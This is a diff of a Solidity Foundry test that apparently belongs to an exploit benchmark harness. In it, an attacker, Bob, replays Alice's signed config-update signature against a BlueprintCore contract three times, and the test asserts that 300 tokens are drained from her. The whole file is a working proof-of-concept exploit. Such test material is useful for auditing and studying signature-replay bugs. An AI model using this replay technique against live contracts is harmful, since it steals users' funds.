@@ -2,87 +2,78 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../src/BlueprintCore.sol";
 
 contract Exploit_112_L11_r1 is ExhibitHarness {
-    uint256 private constant PK = 0xA11CE;
-    uint256 private constant UPDATE_COST = 100;
-    string private constant CONFIG = "base64Proposal";
-    string private constant SERVER = "app.crestal.network";
-
-    address private alice;
-    address private bob;
-    address private worker;
-    bytes32 private pid;
+    address internal alice;
+    address internal bob;
+    uint256 internal constant ALICE_PK = 0xA11CE;
+    bytes32 internal proj;
+    bytes32 internal reqID;
+    string internal constant CFG = "updatedConfig";
+    string internal constant SERVER = "app.crestal.network";
 
     function exploit() internal override {
-        alice = vm.addr(PK);
+        alice = vm.addr(ALICE_PK);
         bob = address(0xB0B);
-        worker = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
-        pid = keccak256("replay-project");
-
-        _setup();
-        (bytes32 requestID, bytes memory sig) = _createAgent();
-        _workerProof(requestID);
-
-        _victim(alice);
-        _attacker(bob);
-
-        uint256 beforeBal = mockToken.balanceOf(alice);
-
-        vm.prank(bob);
-        blueprint.updateWorkerDeploymentConfigWithSig(
-            address(mockToken), pid, requestID, CONFIG, sig
-        );
-
-        assertEq(
-            mockToken.balanceOf(alice),
-            beforeBal - UPDATE_COST,
-            "victim did not lose update fee"
-        );
-
-        (BlueprintCore.Status status, ) = blueprint.requestDeploymentStatus(requestID);
-        assertEq(
-            uint256(status),
-            uint256(BlueprintCore.Status.Pickup),
-            "status not reset to Pickup"
-        );
-
-        vm.prank(worker);
-        blueprint.submitProofOfDeployment(pid, requestID, "old-proof");
-        assertEq(
-            blueprint.getDeploymentProof(requestID),
-            "old-proof",
-            "old proof not resubmitted"
-        );
+        proj = keccak256("replay-project");
 
         _impact("token_decimals", 18);
         _impact("cond_victim_signature", 1);
+        _impact("cond_admin_action", 1);
+
+        _configure();
+        _fundAlice();
+        _createAgentAndProof();
+
+        _victim(alice);
+        _attacker(bob);
+        _protocol(address(blueprint));
+
+        uint256 beforeBal = mockToken.balanceOf(alice);
+        bytes memory sig = _signUpdate();
+
+        _replay(sig);
+        _proof();
+        _replay(sig);
+        _proof();
+        _replay(sig);
+
+        uint256 afterBal = mockToken.balanceOf(alice);
+        assertEq(beforeBal - afterBal, 300e18, "replay did not drain Alice");
     }
 
-    function _setup() private {
+    function _configure() private {
         blueprint.addPaymentAddress(address(mockToken));
         blueprint.setCreateAgentTokenCost(address(mockToken), 0);
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), UPDATE_COST);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 100e18);
+    }
 
-        mockToken.mint(alice, 1000);
+    function _fundAlice() private {
+        mockToken.mint(alice, 1000e18);
         vm.prank(alice);
         mockToken.approve(address(blueprint), type(uint256).max);
     }
 
-    function _createAgent() private returns (bytes32 requestID, bytes memory sig) {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, CONFIG, SERVER);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(PK, digest);
-        sig = abi.encodePacked(r, s, v);
-
+    function _createAgentAndProof() private {
         vm.prank(alice);
-        requestID = blueprint.createAgentWithTokenWithSig(
-            pid, CONFIG, worker, SERVER, address(mockToken), sig
-        );
+        reqID = blueprint.createAgentWithToken(proj, "proposal", workerAddress, "serverURL", address(mockToken));
+        vm.prank(workerAddress);
+        blueprint.submitProofOfDeployment(proj, reqID, "proof1");
     }
 
-    function _workerProof(bytes32 requestID) private {
-        vm.prank(worker);
-        blueprint.submitProofOfDeployment(pid, requestID, "proof1");
+    function _signUpdate() private view returns (bytes memory) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(proj, CFG, SERVER);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(ALICE_PK, digest);
+        return abi.encodePacked(r, s, v);
+    }
+
+    function _replay(bytes memory sig) private {
+        vm.prank(bob);
+        blueprint.updateWorkerDeploymentConfigWithSig(address(mockToken), proj, reqID, CFG, sig);
+    }
+
+    function _proof() private {
+        vm.prank(workerAddress);
+        blueprint.submitProofOfDeployment(proj, reqID, "proof");
     }
 }
